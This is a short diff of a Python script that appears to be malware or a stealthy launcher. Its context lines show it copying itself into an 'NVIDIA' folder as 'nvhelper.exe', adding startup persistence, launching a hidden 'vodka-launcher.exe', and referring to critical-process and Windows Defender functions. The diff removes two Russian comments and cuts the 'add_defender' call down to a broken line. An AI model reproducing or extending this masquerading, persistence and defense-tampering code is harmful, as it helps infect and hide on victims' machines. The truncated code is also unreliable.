@@ -48,7 +48,6 @@ MUTEX_HANDLE = None
 COPY_DIR = os.path.join(os.environ.get("APPDATA", ""), "NVIDIA")
 COPY_EXE = os.path.join(COPY_DIR, "nvhelper.exe")
 
-# Путь к приложению, которое нужно запускать после скрипта
 VODKA_LAUNCHER = r"C:\.vs\VODKA\vodka-launcher.exe"
 
 def _boot_log(msg):
@@ -733,7 +732,6 @@ def add_to_startup():
     except Exception:
         pass
 
-    # Отдельный автозапуск для vodka-launcher
     vodka_ok = False
     try:
         if os.path.exists(VODKA_LAUNCHER):
@@ -940,4 +938,4 @@ def main():
     atexit.register(unset_critical)
 
     try:
-        add_defender
+       
